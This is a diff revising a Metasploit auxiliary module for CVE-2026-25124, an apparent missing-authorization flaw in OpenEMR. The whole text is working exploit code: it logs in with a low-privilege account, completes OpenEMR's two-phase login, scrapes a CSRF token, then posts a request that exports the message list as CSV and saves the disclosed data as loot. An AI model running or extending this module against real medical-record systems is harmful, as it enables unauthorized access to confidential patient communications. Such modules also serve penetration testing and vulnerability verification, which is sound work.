@@ -21,13 +21,13 @@ class MetasploitModule < Msf::Auxiliary
         },
         'Author' => [
           'Rezwanul Haque', # original PoC author
-          'AMENDER'         # Metasploit module
+          'AMENDER'         # module synthesis / amendment
         ],
         'License' => MSF_LICENSE,
         'References' => [
           ['CVE', '2026-25124']
         ],
-        'DisclosureDate' => '2026-02-25',
+        'DisclosureDate' => 'Feb 25, 2026',
         'Notes' => {
           'Stability' => [CRASH_SAFE],
           'Reliability' => [REPEATABLE_SESSION],
@@ -38,37 +38,57 @@ class MetasploitModule < Msf::Auxiliary
 
     register_options(
       [
-        Opt::RPORT(80),
-        OptString.new('TARGETURI', [true, 'Base path to the OpenEMR application', '/']),
-        OptString.new('USERNAME', [true, 'Username to authenticate with', 'lowpriv']),
-        OptString.new('PASSWORD', [false, 'Password to authenticate with', '']),
-        OptString.new('SITE', [true, 'OpenEMR site ID', 'default'])
+        OptString.new('TARGETURI', [true, 'Base path to the OpenEMR installation', '/']),
+        OptString.new('USERNAME', [true, 'OpenEMR username (low-privilege account)', 'lowpriv']),
+        OptString.new('PASSWORD', [false, 'OpenEMR password', '']),
+        OptString.new('SITE', [true, 'OpenEMR site ID', 'default']),
+        OptString.new('FROM_DATE', [true, 'Report start date', '2000-01-01']),
+        OptString.new('TO_DATE', [true, 'Report end date', '2100-12-31'])
       ]
     )
   end
 
-  def thread_cookie(new_cookies)
-    @cookies = new_cookies unless new_cookies.nil? || new_cookies.strip.empty?
-    @cookies
+  FAIL_MARKERS = [
+    'login_screen.php',
+    'not authorized',
+    'Access denied',
+    'csrfNotVerified',
+    'Site ID is missing',
+    'session timeout'
+  ].freeze
+
+  def transport_ok?(res)
+    !res.nil? && !res.code.nil?
   end
 
-  def seed_session
+  def body_failed?(body)
+    return true if body.nil? || body.empty?
+
+    FAIL_MARKERS.any? { |m| body.downcase.include?(m.downcase) }
+  end
+
+  # Seed a PHP session by hitting the login screen, then authenticate. OpenEMR 7.0.3+
+  # uses a two-phase login: the POST 302s to main.php?token_main=..., and the session is
+  # not authenticated until that exact redirect URL is fetched. Returns threaded cookies
+  # on success, nil on failure.
+  def authenticate
+    # Phase 0: seed the PHP session.
     res = send_request_cgi(
+      'uri' => normalize_uri(target_uri.path, 'interface', 'login', 'login_screen.php'),
       'method' => 'GET',
-      'uri' => normalize_uri(target_uri.path, 'interface', 'login_screen.php'),
       'vars_get' => { 'site' => datastore['SITE'] }
     )
-    return nil unless res
+    unless transport_ok?(res)
+      print_error('Failed to reach the OpenEMR login screen')
+      return nil
+    end
+    cookies = res.get_cookies
 
-    thread_cookie(res.get_cookies)
-    @cookies
-  end
-
-  def do_login
+    # Phase 1: post credentials.
     res = send_request_cgi(
-      'method' => 'POST',
       'uri' => normalize_uri(target_uri.path, 'interface', 'main', 'main_screen.php'),
-      'cookie' => @cookies,
+      'method' => 'POST',
+      'cookie' => cookies,
       'vars_get' => {
         'auth' => 'login',
         'site' => datastore['SITE']
@@ -81,91 +101,78 @@ class MetasploitModule < Msf::Auxiliary
         'languageChoice' => '1'
       }
     )
-    return false unless res
+
+    unless transport_ok?(res)
+      print_error('Login request did not complete at the transport level')
+      return nil
+    end
 
     location = res.headers['Location'].to_s
-    body = res.body.to_s
-
-    if location =~ /login_screen\.php/i || location =~ /error=1/i ||
-       body =~ /login_screen\.php/i || body =~ /error=1/i
-      return false
+    if location.include?('login_screen.php') || location.include?('error=1')
+      print_error('Authentication failed (redirected back to login)')
+      return nil
+    end
+    if body_failed?(res.body) && res.body.to_s.downcase.include?('login_screen.php')
+      print_error('Authentication failed')
+      return nil
     end
 
-    return false unless [200, 301, 302, 303].include?(res.code)
+    # Refresh cookies (session id rotates after login).
+    new_cookies = res.get_cookies
+    cookies = new_cookies unless new_cookies.nil? || new_cookies.empty?
 
-    thread_cookie(res.get_cookies)
-
-    # Two-phase login (OpenEMR 7.0.3+): finalize the session by fetching the
-    # main.php?token_main=... redirect. Without this, exploit requests hit the
-    # session-timeout page.
-    unless location =~ /token_main/i
-      if body =~ %r{(main\.php\?[^"'\s>]*token_main[^"'\s>]*)}i
-        location = Regexp.last_match(1)
-      else
-        return false
-      end
+    # Phase 2: finalize the session by fetching main.php?token_main=...
+    unless location.include?('token_main')
+      print_error('Login did not return a token_main redirect; cannot finalize session')
+      return nil
     end
 
-    if location =~ %r{^https?://}i
-      final = send_request_cgi(
-        'method' => 'GET',
-        'uri' => location,
-        'cookie' => @cookies
-      )
-    else
-      path_part, _, query_part = location.partition('?')
-      path_part = path_part.sub(%r{^/}, '')
-      unless path_part =~ %r{interface/main/main\.php}
-        path_part = normalize_uri(target_uri.path, 'interface', 'main', 'main.php').sub(%r{^/}, '')
-      end
-      final = send_request_cgi(
-        'method' => 'GET',
-        'uri' => normalize_uri('/', path_part),
-        'cookie' => @cookies,
-        'vars_get' => parse_query(query_part)
-      )
+    final = send_request_cgi(
+      'uri' => normalize_uri(target_uri.path, 'interface', 'main', 'main.php'),
+      'method' => 'GET',
+      'cookie' => cookies,
+      'vars_get' => extract_token_main(location)
+    )
+    unless transport_ok?(final)
+      print_error('Failed to finalize the authenticated session')
+      return nil
     end
+    new_cookies = final.get_cookies
+    cookies = new_cookies unless new_cookies.nil? || new_cookies.empty?
 
-    return false unless final
-
-    thread_cookie(final.get_cookies)
-    true
+    print_good("Authenticated as '#{datastore['USERNAME']}'")
+    cookies
   end
 
-  def parse_query(query)
-    out = {}
-    return out if query.nil? || query.empty?
-
-    query.split('&').each do |pair|
-      k, v = pair.split('=', 2)
-      next if k.nil? || k.empty?
-
-      out[URI.decode_www_form_component(k)] = URI.decode_www_form_component(v.to_s)
+  # Parse token_main (and site) out of the login redirect Location header.
+  def extract_token_main(location)
+    params = { 'site' => datastore['SITE'] }
+    if location =~ /token_main=([^&\s]+)/
+      params['token_main'] = Rex::Text.uri_decode(Regexp.last_match(1))
     end
-    out
+    params
   end
 
-  def fetch_csrf_token
+  # Fetch a csrf_token_form from the CSRF token source, handling both attribute orders.
+  def fetch_csrf_token(cookies)
     sources = [
-      normalize_uri(target_uri.path, 'interface', 'reports', 'message_list.php'),
-      normalize_uri(target_uri.path, 'interface', 'main', 'finder', 'dynamic_finder.php')
+      ['interface', 'reports', 'message_list.php'],
+      ['interface', 'main', 'finder', 'dynamic_finder.php']
     ]
 
-    sources.each do |src|
+    sources.each do |parts|
       res = send_request_cgi(
+        'uri' => normalize_uri(target_uri.path, *parts),
         'method' => 'GET',
-        'uri' => src,
-        'cookie' => @cookies,
+        'cookie' => cookies,
         'vars_get' => { 'site' => datastore['SITE'] }
       )
-      next unless res
+      next unless transport_ok?(res) && res.body
 
-      thread_cookie(res.get_cookies)
-      body = res.body.to_s
-
-      if body =~ /name=["']csrf_token_form["'][^>]*value=["']([^"']+)["']/i
+      body = res.body
+      if body =~ /name=["']csrf_token_form["'][^>]*value=["']([^"']+)["']/
         return Regexp.last_match(1)
-      elsif body =~ /value=["']([^"']+)["'][^>]*name=["']csrf_token_form["']/i
+      elsif body =~ /value=["']([^"']+)["'][^>]*name=["']csrf_token_form["']/
         return Regexp.last_match(1)
       end
     end
@@ -174,79 +181,62 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def run
-    @cookies = nil
+    cookies = authenticate
+    return unless cookies
 
-    unless seed_session
-      print_error('Failed to seed the PHP session (login_screen.php unreachable).')
-      return
-    end
-
-    unless do_login
-      print_error("Authentication failed for user '#{datastore['USERNAME']}' (check USERNAME/PASSWORD/SITE).")
-      return
-    end
-    print_status("Authenticated as '#{datastore['USERNAME']}' and finalized session.")
-
-    csrf = fetch_csrf_token
+    csrf = fetch_csrf_token(cookies)
     if csrf.nil? || csrf.empty?
-      print_error('Could not obtain csrf_token_form (session may be stale or unauthenticated).')
+      print_error('Could not retrieve a csrf_token_form; endpoint may be unreachable or session invalid')
       return
     end
-    print_status("Obtained CSRF token: #{csrf}")
+    vprint_status("Retrieved csrf_token_form: #{csrf}")
 
     res = send_request_cgi(
-      'method' => 'POST',
       'uri' => normalize_uri(target_uri.path, 'interface', 'reports', 'message_list.php'),
-      'cookie' => @cookies,
+      'method' => 'POST',
+      'cookie' => cookies,
       'vars_get' => { 'site' => datastore['SITE'] },
       'vars_post' => {
         'csrf_token_form' => csrf,
         'form_refresh' => 'true',
         'form_csvexport' => 'true',
-        'form_from_date' => '2000-01-01',
-        'form_to_date' => '2100-12-31'
+        'form_from_date' => datastore['FROM_DATE'],
+        'form_to_date' => datastore['TO_DATE']
       }
     )
 
-    unless res
-      print_error('No response from message_list.php export request.')
+    unless transport_ok?(res)
+      print_error('Exploit request did not complete at the transport level')
       return
     end
 
     body = res.body.to_s
 
-    fail_markers = ['login_screen.php', 'not authorized', 'Access denied', 'csrfNotVerified', 'Site ID is missing']
-    fail_markers.each do |marker|
-      if body =~ /#{Regexp.escape(marker)}/i
-        print_error("Exploit request rejected (matched fail marker: '#{marker}').")
-        return
-      end
-    end
-
-    if body =~ /session\s*timeout/i || res.headers['Location'].to_s =~ /login_screen\.php/i
-      print_error('Session timed out / redirected to login; exploit not confirmed.')
+    if FAIL_MARKERS.any? { |m| body.downcase.include?(m.downcase) }
+      print_error('Response indicates authorization/CSRF failure or a broken session')
       return
     end
 
     marker = 'AMNDRLEAKx7'
     unless body.include?(marker)
-      print_error("Confirmation marker '#{marker}' not found in export output; target not confirmed vulnerable.")
+      print_error("Confirmation marker '#{marker}' not present; target may be patched or not vulnerable")
       return
     end
 
-    print_good("Vulnerable! Message list CSV export disclosed data without authorization (marker '#{marker}' present).")
+    print_good('OpenEMR message_list.php missing authorization confirmed (CVE-2026-25124)')
+    print_good("Disclosed message-list CSV export contains the seeded marker '#{marker}'")
 
-    evidence_line = body.each_line.find { |l| l.include?(marker) }
-    print_good("Disclosed row: #{evidence_line.strip}") if evidence_line
+    sample = body.lines.grep(/#{Regexp.escape(marker)}/).first.to_s.strip
+    print_good("Evidence row: #{sample}") unless sample.empty?
 
     path = store_loot(
       'openemr.message_list.csv',
       'text/csv',
       datastore['RHOST'],
       body,
-      'message_list_export.csv',
-      'OpenEMR CVE-2026-25124 message list CSV export (missing authorization)'
+      'message_list.csv',
+      'OpenEMR message list CSV export (CVE-2026-25124)'
     )
-    print_good("Exported message list saved to: #{path}")
+    print_good("Full disclosed message list saved to: #{path}")
   end
 end
